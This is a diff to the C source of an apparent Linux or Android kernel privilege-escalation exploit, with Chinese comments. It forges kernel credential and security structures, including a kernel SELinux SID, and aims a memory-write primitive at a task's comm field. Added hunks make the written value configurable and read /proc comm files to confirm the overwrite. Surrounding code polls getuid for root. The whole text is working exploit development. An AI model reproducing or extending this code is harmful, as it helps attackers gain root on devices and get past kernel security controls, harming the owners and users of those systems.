@@ -2896,6 +2896,10 @@ static void stamp_waiter(void)
                 *(uint32_t *)(buf + 0xF4) = 1;                                    /* tss->sid = SECINITSID_KERNEL */
                 *(uint64_t *)(buf + 0x78) = _bufa + 0xF0UL;                       /* cred->security */
                 *(uint64_t *)(buf + 0x80) = _fakec;                               /* 写入值 */
+                /* ★A641: 可覆盖写入值（comm 身份测试用）——写成可打印魔数 "IAMWRITE"
+                 * 后，无论哪个 task 的 comm 被打中，ps/扫描都能直接看出来，比"非可打印"判据可靠。*/
+                if (getenv("G12_WRITE_VAL"))
+                    *(uint64_t *)(buf + 0x80) = (uint64_t)strtoull(getenv("G12_WRITE_VAL"), NULL, 0);
                 /* ★A621: G12_TGT_REL 可把目标改成 task 上任意偏移（例如 comm=0x8B8）——
                  * 写入值 a _bufa 是指针字节，落地后 /proc/<pid>/comm 会从 "glfZ" 变成乱码，
                  * 以此判定"被写的 task 是否就是本进程"。 */
@@ -4024,6 +4028,18 @@ static int run_stage(uint64_t pc, uint64_t right)
             __sync_synchronize(); g_verify_go = 1;   /* ★A586: 放行 W 自己取证（仅在 uid 未变时） */
             { char _bt[96]; snprintf(_bt, sizeof _bt, "trig-ret=%d errno=%d done=%d",
                 g_trig_ret, g_trig_errno, g_trig_done); mark(_bt); }
+            /* ★A642: 进程内自证 —— 读自己的 comm（/proc/thread-self/comm，指向调用线程）。
+             * comm 靶落地 ⇒ 本线程 comm 被写成指针字节 ⇒ 这一行会带出非可打印内容。
+             * 好处：不依赖外部扫描时序，也不会被"设备随后挂掉"抹掉判据。*/
+            if (getenv("G12_COMM_SELF_CHECK")) {
+                int _cf = open("/proc/thread-self/comm", O_RDONLY);
+                char _cc[64]; int _cn = -1;
+                if (_cf >= 0) { _cn = (int)read(_cf, _cc, sizeof _cc - 1); close(_cf); }
+                if (_cn > 0) { int _z; _cc[_cn] = 0;
+                    for (_z = 0; _z < _cn; _z++) if (_cc[_z] == '\n') _cc[_z] = 0;
+                    { char _cm[128]; snprintf(_cm, sizeof _cm, "selfcomm=[%s] n=%d", _cc, _cn); mark(_cm); } }
+                else mark("selfcomm-read-fail");
+            }
             /* ★A594: 先存 mmap；若 uid 已是 0，则**停止一切系统调用**，改纯自旋（交给外部读文件/读 /proc） */
             { int _u0 = (int)syscall(SYS_getuid);
               if (g_ev) { g_ev[2] = 0x47530000u | ((unsigned)_u0 & 0xffffu); g_ev[3] = 0x4d41494eu; __sync_synchronize(); }
@@ -4034,6 +4050,17 @@ static int run_stage(uint64_t pc, uint64_t right)
                   }
               }
               { char _b0[96]; snprintf(_b0, sizeof _b0, "fv-first=%d (0=SUCCESS)", _u0); mark(_b0); } }
+            /* ★A642b: 主线程自证 —— /proc/self/comm 是**线程组 leader（主线程）**的 comm。
+             * 若 g_task 指的是主线程的 task_struct，则 comm 靶落地后这里会变成非可打印内容。*/
+            if (getenv("G12_COMM_SELF_CHECK")) {
+                int _cf2 = open("/proc/self/comm", O_RDONLY);
+                char _cc2[64]; int _cn2 = -1;
+                if (_cf2 >= 0) { _cn2 = (int)read(_cf2, _cc2, sizeof _cc2 - 1); close(_cf2); }
+                if (_cn2 > 0) { int _z2; _cc2[_cn2] = 0;
+                    for (_z2 = 0; _z2 < _cn2; _z2++) if (_cc2[_z2] == '\n') _cc2[_z2] = 0;
+                    { char _cm2[128]; snprintf(_cm2, sizeof _cm2, "maincomm=[%s] n=%d", _cc2, _cn2); mark(_cm2); } }
+                else mark("maincomm-read-fail");
+            }
             { int _n5, _hit = -1, _first = -1;
               for (_n5 = 0; _n5 < 4000; _n5++) {
                   int _u = (int)syscall(SYS_getuid);
